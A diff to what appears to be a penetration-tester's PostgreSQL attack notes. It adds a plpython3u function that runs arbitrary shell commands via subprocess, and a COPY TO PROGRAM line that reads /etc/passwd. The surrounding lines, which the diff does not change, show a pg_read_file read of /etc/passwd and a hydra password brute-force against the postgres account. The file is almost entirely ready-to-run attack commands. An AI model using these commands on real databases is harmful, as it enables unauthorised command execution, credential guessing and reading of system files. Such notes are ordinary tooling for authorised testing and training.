@@ -48,4 +48,20 @@ SELECT pg_read_file('/etc/passwd');
 hydra -l postgres -P passwords.txt postgres://$IP
 ```
 
-> Full details: [[04 - Enumeration/35 - PostgreSQL Enumeration|PostgreSQL Enumeration]]
+## Command execution — UDF (superuser, alternative to COPY)
+
+```sql
+CREATE OR REPLACE FUNCTION cmd(text) RETURNS text AS $$
+  import subprocess; return subprocess.check_output(args, shell=True).decode()
+$$ LANGUAGE plpython3u;
+SELECT cmd('id');
+```
+
+## More enumeration
+
+```sql
+\du                                   -- list roles
+SELECT datname FROM pg_database;      -- databases
+COPY (SELECT '') TO PROGRAM 'cat /etc/passwd';   -- file read via COPY
+```
+
